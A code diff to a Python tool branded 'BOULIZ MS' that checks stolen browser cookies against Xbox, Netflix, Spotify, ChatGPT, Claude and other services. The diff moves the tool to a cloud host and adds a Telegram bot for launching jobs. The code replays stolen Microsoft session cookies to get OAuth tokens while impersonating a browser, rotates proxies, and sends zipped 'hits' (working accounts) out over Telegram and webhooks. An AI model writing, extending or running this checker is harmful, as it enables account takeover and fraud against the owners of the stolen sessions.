@@ -1,4 +1,4 @@
-# language: Python, file: blfn.py, target: Windows 11, Python 3.10+
+# language: Python, file: blfn.py, target: Render Singapore (1 CPU / 2 GB RAM), Python 3.10+
 from __future__ import annotations
 import base64
 import copy
@@ -60,7 +60,7 @@ SERVICE_COMMANDS = [
 ]
 
 DEFAULT_CONFIG = {
-    "threads": 30,
+    "threads": 32,
     "proxy_enabled": False,
     "proxy_type": "HTTP",
     "proxy_path": "proxy.txt",
@@ -79,6 +79,10 @@ _CONFIG_PATH_CACHE: Path | None = None
 _REVOKED_PATH_CACHE: Path | None = None
 _BOT_INIT_LOCK = threading.Lock()
 _BOT_INITIALIZED = False
+_HTTP_SESSION: requests.Session | None = None
+_SESSION_LOCK = threading.Lock()
+_JOB_LOCK = threading.Lock()
+_ACTIVE_JOB: str | None = None
 
 # Dark obsidian + neon emerald (#00FF66) + cyan UI palette
 RESET = "\x1b[0m"
@@ -86,15 +90,29 @@ BOLD = "\x1b[1m"
 BG_VOID = "\x1b[48;2;8;10;14m"
 BG_CARD = "\x1b[48;2;14;18;25m"
 NEON_GREEN = "\x1b[38;2;0;255;102m"
-NEON_MINT = "\x1b[38;2;88;255;164m"
 NEON_CYAN = "\x1b[38;2;0;230;255m"
-NEON_BLUE = "\x1b[38;2;80;155;255m"
-NEON_GOLD = "\x1b[38;2;255;212;60m"
-NEON_RED = "\x1b[38;2;255;75;98m"
-TEXT_WHITE = "\x1b[38;2;242;246;252m"
 TEXT_DIM = "\x1b[38;2;120;134;156m"
 
 _ANSI_RE = re.compile(r"\x1b\[[0-9;]*m")
+
+
+def get_http_session(pool_size: int = 64) -> requests.Session:
+    """Reuse a keep-alive HTTP pool tuned for 1 CPU / 2 GB RAM Singapore nodes."""
+    global _HTTP_SESSION
+    if _HTTP_SESSION is not None:
+        return _HTTP_SESSION
+    with _SESSION_LOCK:
+        if _HTTP_SESSION is None:
+            s = requests.Session()
+            adapter = requests.adapters.HTTPAdapter(
+                pool_connections=pool_size,
+                pool_maxsize=pool_size,
+                max_retries=1,
+            )
+            s.mount("https://", adapter)
+            s.mount("http://", adapter)
+            _HTTP_SESSION = s
+    return _HTTP_SESSION
 
 
 def _host_binding_material() -> bytes:
@@ -297,11 +315,6 @@ def _pad_left(cols: int, width: int) -> str:
     return " " * max(0, (cols - width) // 2)
 
 
-def _clear_screen() -> None:
-    if sys.stdout.isatty():
-        print(f"{BG_VOID}\x1b[2J\x1b[H{RESET}", end="", flush=True)
-
-
 def _center_print(text: str = "", width: int | None = None) -> None:
     cols = _term_cols()
     w = width if width is not None else _vis_len(text)
@@ -382,7 +395,7 @@ def load_config() -> dict:
         cfg["user_tg_chat_id"] = env_chat
     if os.environ.get("THREADS"):
         try:
-            cfg["threads"] = max(1, min(500, int(os.environ["THREADS"])))
+            cfg["threads"] = max(1, min(64, int(os.environ["THREADS"])))
         except ValueError:
             pass
     if os.environ.get("PROXY_ENABLED"):
@@ -416,11 +429,13 @@ def verify_key_with_github(key_input: str, already_saved: bool = False) -> tuple
         os.environ.get("KEYS_URL", "").strip()
         or "https://raw.githubusercontent.com/igwewillneverknow/keylog/refs/heads/main/v3.json"
     )
+    session = get_http_session()
     try:
-        r = requests.get(url, timeout=10)
+        r = session.get(url, timeout=6)
         if r.status_code != 200:
-            url = open_github_url()
-            r = requests.get(url, timeout=10)
+            fallback = open_github_url()
+            if fallback:
+                r = session.get(fallback, timeout=6)
         if r.status_code != 200:
             return False, 0, "GitHub unreachable"
 
@@ -447,6 +462,17 @@ def _resolve_tg_credentials(config: dict) -> tuple[str, str]:
     return token, chat_id
 
 
+def _tg_call(token: str, method: str, payload: dict | None = None, timeout: int = 8) -> dict:
+    url = f"https://api.telegram.org/bot{token}/{method}"
+    try:
+        r = get_http_session().post(url, json=payload or {}, timeout=timeout)
+        if r.status_code == 409:
+            return {"ok": False, "conflict": True}
+        return r.json() if r.ok else {"ok": False}
+    except Exception:
+        return {"ok": False}
+
+
 def setup_telegram_bot_commands_and_welcome(config: dict) -> None:
     """Register all 8 service bot commands via setMyCommands and send welcome message once."""
     global _BOT_INITIALIZED
@@ -458,21 +484,13 @@ def setup_telegram_bot_commands_and_welcome(config: dict) -> None:
             return
 
         commands_payload = [{"command": cmd, "description": desc} for cmd, desc in SERVICE_COMMANDS]
-        try:
-            requests.post(
-                f"https://api.telegram.org/bot{token}/setMyCommands",
-                json={"commands": commands_payload},
-                timeout=12,
-            )
-        except Exception:
-            pass
+        _tg_call(token, "setMyCommands", {"commands": commands_payload}, timeout=8)
 
         if chat_id and config.get("user_tg_enabled", True):
             region = os.environ.get("RENDER_REGION", "singapore")
-            plan = os.environ.get("RENDER_COMPUTE_PLAN", "starter")
             welcome_text = (
                 f"⚡ *BOULIZ MS — Render ({region.upper()})*\n"
-                f"Compute Plan: `{plan}` | Output: *ZIP-ONLY*\n\n"
+                f"Profile: `1 CPU / 2 GB RAM` | Output: *ZIP-ONLY*\n\n"
                 f"*8 Available Services:*\n"
                 f"1. `/fortnite` — Fortnite Checker\n"
                 f"2. `/xbox` — Xbox Checker\n"
@@ -485,14 +503,12 @@ def setup_telegram_bot_commands_and_welcome(config: dict) -> None:
                 f"ZIP archives are auto-extracted before checking and hits are delivered as `.zip`.\n"
                 f"Credits: {XBOX_LINK}"
             )
-            try:
-                requests.post(
-                    f"https://api.telegram.org/bot{token}/sendMessage",
-                    json={"chat_id": chat_id, "text": welcome_text, "parse_mode": "Markdown"},
-                    timeout=12,
-                )
-            except Exception:
-                pass
+            _tg_call(
+                token,
+                "sendMessage",
+                {"chat_id": chat_id, "text": welcome_text, "parse_mode": "Markdown"},
+                timeout=8,
+            )
 
         _BOT_INITIALIZED = True
 
@@ -525,18 +541,14 @@ def dispatch_hit_notifications(config: dict, service_name: str, summary_plain: s
         try:
             if file_path and os.path.exists(file_path) and file_path.lower().endswith(".zip"):
                 with open(file_path, "rb") as f:
-                    requests.post(
+                    get_http_session().post(
                         f"https://api.telegram.org/bot{token}/sendDocument",
                         data={"chat_id": chat_id, "caption": caption[:1024], "parse_mode": "Markdown"},
                         files={"document": (os.path.basename(file_path), f)},
-                        timeout=25,
+                        timeout=20,
                     )
             else:
-                requests.post(
-                    f"https://api.telegram.org/bot{token}/sendMessage",
-                    json={"chat_id": chat_id, "text": caption[:4096], "parse_mode": "Markdown"},
-                    timeout=12,
-                )
+                _tg_call(token, "sendMessage", {"chat_id": chat_id, "text": caption[:4096], "parse_mode": "Markdown"}, timeout=8)
         except Exception:
             pass
 
@@ -557,7 +569,7 @@ def dispatch_hit_notifications(config: dict, service_name: str, summary_plain: s
             ],
         }
         try:
-            requests.post(wh_url, json=payload, timeout=10)
+            get_http_session().post(wh_url, json=payload, timeout=8)
         except Exception:
             pass
 
@@ -656,7 +668,7 @@ def _run_threaded_service(
     check_fn,
     format_hit_entry,
 ) -> Path | None:
-    """Thread-safe queue runner that extracts ZIPs, checks 100% of files, and outputs only a ZIP."""
+    """Thread-safe queue runner tuned for 1 CPU / 2 GB RAM with ZIP-only output."""
     requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
     timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
     extract_dir = get_results_root() / f".extract_{service_key}_{timestamp}"
@@ -669,7 +681,7 @@ def _run_threaded_service(
         shutil.rmtree(stage_dir, ignore_errors=True)
         return None
 
-    num_threads = max(1, min(256, int(config.get("threads", 30))))
+    num_threads = max(1, min(48, int(config.get("threads", 32))))
     proxies_list = load_proxies_from_config(config)
     work_queue: queue.Queue[tuple[int, str]] = queue.Queue()
     for idx, p in enumerate(paths):
@@ -708,8 +720,9 @@ def _run_threaded_service(
             finally:
                 work_queue.task_done()
 
-    with ThreadPoolExecutor(max_workers=min(num_threads, len(paths))) as pool:
-        futures = [pool.submit(_worker, i) for i in range(min(num_threads, len(paths)))]
+    worker_count = min(num_threads, len(paths))
+    with ThreadPoolExecutor(max_workers=worker_count) as pool:
+        futures = [pool.submit(_worker, i) for i in range(worker_count)]
         for fut in as_completed(futures):
             fut.result()
 
@@ -780,9 +793,9 @@ def check_one_xbox(path: str, raw_content: str, proxy: dict[str, str] | None = N
     muid, authp, email, country = parse_xbox_cookies(raw_content)
     if not muid or not authp:
         return {"status": "Bad", "filename": filename}
-    s = cffi_requests.Session(impersonate="safari17_0") if HAS_CFFI else requests.Session()
-    s.headers.update({"Cookie": f"MUID={muid}; __Host-MSAAUTHP={authp}"})
-    req_kwargs: dict = {"timeout": 15}
+    s = cffi_requests.Session(impersonate="safari17_0") if HAS_CFFI else get_http_session()
+    headers = {"Cookie": f"MUID={muid}; __Host-MSAAUTHP={authp}"}
+    req_kwargs: dict = {"timeout": 10, "headers": headers, "allow_redirects": False}
     if proxy:
         req_kwargs["proxies"] = proxy
     oauth_url = (
@@ -791,7 +804,7 @@ def check_one_xbox(path: str, raw_content: str, proxy: dict[str, str] | None = N
         "scope=service::user.auth.xboxlive.com::MBI_SSL&display=touch&response_type=token&locale=en"
     )
     try:
-        r = s.get(oauth_url, allow_redirects=False, **req_kwargs)
+        r = s.get(oauth_url, **req_kwargs)
         loc = r.headers.get("Location", "")
         ms_token = (urllib.parse.parse_qs(urllib.parse.urlparse(loc).fragment).get("access_token") or [""])[0] if "#" in loc else ""
         if not ms_token:
@@ -893,17 +906,125 @@ CHECKER_DISPATCH = {
 }
 
 
+def _handle_telegram_command(text: str, chat_id: str, token: str, cfg: dict) -> None:
+    global _ACTIVE_JOB
+    cmd = text.strip().split()[0].lower().lstrip("/")
+    if "@" in cmd:
+        cmd = cmd.split("@", 1)[0]
+
+    if cmd == "start":
+        _tg_call(
+            token,
+            "sendMessage",
+            {
+                "chat_id": chat_id,
+                "text": "⚡ Fast 1 CPU / 2 GB RAM Singapore bot ready. Commands: /fortnite, /xbox, /netflix, /claude, /spotify, /prime, /youtube, /chatgpt, /status",
+            },
+        )
+        return
+
+    if cmd == "status":
+        t0 = time.monotonic()
+        _tg_call(token, "getMe", timeout=5)
+        ping_ms = int((time.monotonic() - t0) * 1000)
+        with _JOB_LOCK:
+            busy = _ACTIVE_JOB or "idle"
+        _tg_call(
+            token,
+            "sendMessage",
+            {
+                "chat_id": chat_id,
+                "text": f"Region: {os.environ.get('RENDER_REGION', 'singapore')} | Plan: 1 CPU / 2 GB RAM | Job: {busy} | TG RTT: {ping_ms}ms",
+            },
+        )
+        return
+
+    if cmd in CHECKER_DISPATCH:
+        label, runner = CHECKER_DISPATCH[cmd]
+        source_dir = os.environ.get("COOKIE_SOURCE", "/var/data/vault/hits")
+        with _JOB_LOCK:
+            if _ACTIVE_JOB is not None:
+                _tg_call(token, "sendMessage", {"chat_id": chat_id, "text": f"⏳ Already running {_ACTIVE_JOB}. Wait for it to finish."})
+                return
+            _ACTIVE_JOB = label
+
+        _tg_call(token, "sendMessage", {"chat_id": chat_id, "text": f"▶ Running {label} on {source_dir}..."})
+
+        def _job():
+            global _ACTIVE_JOB
+            try:
+                fast_cfg = dict(cfg)
+                fast_cfg["threads"] = min(int(cfg.get("threads", 32)), 48)
+                zip_out = runner(source_dir, fast_cfg)
+                msg = f"✅ {label} done -> {zip_out.name}" if zip_out else f"ℹ️ {label} done — 0 hits."
+                _tg_call(token, "sendMessage", {"chat_id": chat_id, "text": msg})
+            finally:
+                with _JOB_LOCK:
+                    _ACTIVE_JOB = None
+
+        threading.Thread(target=_job, daemon=True).start()
+
+
+def poll_telegram_commands(cfg: dict, stop_event: threading.Event) -> None:
+    """Long-poll Telegram updates cleanly with conflict backoff."""
+    token, allowed_chat = _resolve_tg_credentials(cfg)
+    if not token:
+        return
+
+    _tg_call(token, "deleteWebhook", {"drop_pending_updates": False}, timeout=8)
+    offset = 0
+    conflict_backoff = 3.0
+
+    while not stop_event.is_set():
+        data = _tg_call(
+            token,
+            "getUpdates",
+            {"offset": offset, "timeout": 25, "allowed_updates": ["message"]},
+            timeout=35,
+        )
+        if isinstance(data, dict) and data.get("conflict"):
+            time.sleep(conflict_backoff)
+            conflict_backoff = min(conflict_backoff * 1.5, 20.0)
+            continue
+        conflict_backoff = 3.0
+
+        updates = data.get("result") if isinstance(data, dict) else None
+        if not isinstance(updates, list):
+            time.sleep(1.0)
+            continue
+
+        for upd in updates:
+            upd_id = upd.get("update_id")
+            if isinstance(upd_id, int):
+                offset = upd_id + 1
+            msg = upd.get("message") or {}
+            chat_id = str((msg.get("chat") or {}).get("id", ""))
+            text = str(msg.get("text") or "")
+            if not text.startswith("/"):
+                continue
+            if allowed_chat and chat_id != str(allowed_chat):
+                continue
+            threading.Thread(
+                target=_handle_telegram_command,
+                args=(text, chat_id, token, cfg),
+                daemon=True,
+            ).start()
+
+
 def _start_render_health_server() -> None:
     port = int(os.environ.get("PORT", "10000"))
     region = os.environ.get("RENDER_REGION", "singapore")
-    plan = os.environ.get("RENDER_COMPUTE_PLAN", "starter")
+    plan = os.environ.get("RENDER_COMPUTE_PLAN", "1c-2g")
 
     class HealthHandler(BaseHTTPRequestHandler):
         def do_GET(self):
+            with _JOB_LOCK:
+                active = _ACTIVE_JOB
             body = json.dumps({
                 "status": "ok",
                 "region": region,
                 "plan": plan,
+                "active_job": active,
                 "services": 8,
                 "output": "zip_only",
             }).encode("utf-8")
@@ -924,26 +1045,24 @@ def main() -> None:
     _enable_vt_mode()
     _start_render_health_server()
     cfg = load_config()
-    setup_telegram_bot_commands_and_welcome(cfg)
+    stop_event = threading.Event()
+
+    threading.Thread(target=setup_telegram_bot_commands_and_welcome, args=(cfg,), daemon=True).start()
+    threading.Thread(target=poll_telegram_commands, args=(cfg, stop_event), daemon=True).start()
 
     region = os.environ.get("RENDER_REGION", "singapore")
-    plan = os.environ.get("RENDER_COMPUTE_PLAN", "starter")
-    print(f"[Render] Region={region} Plan={plan} Services=8 Output=ZIP-ONLY", flush=True)
+    print(f"[Render] Region={region} Plan=1c-2g Services=8 Output=ZIP-ONLY", flush=True)
 
     saved_key = str(cfg.get("saved_key", "")).strip()
     if saved_key:
         ok, days, msg = verify_key_with_github(saved_key, already_saved=True)
         print(f"[Auth] {msg} ({days}d)" if ok else f"[Auth] {msg}", flush=True)
 
-    source_dir = os.environ.get("COOKIE_SOURCE", "/var/data/vault/hits")
-    service = os.environ.get("CHECKER_SERVICE", "xbox").strip().lower()
-    if os.path.exists(source_dir) and service in CHECKER_DISPATCH:
-        label, runner = CHECKER_DISPATCH[service]
-        zip_out = runner(source_dir, cfg)
-        print(f"[{label}] ZIP output: {zip_out}", flush=True)
-
-    while True:
-        time.sleep(60)
+    try:
+        while True:
+            time.sleep(60)
+    except KeyboardInterrupt:
+        stop_event.set()
 
 
 if __name__ == "__main__":
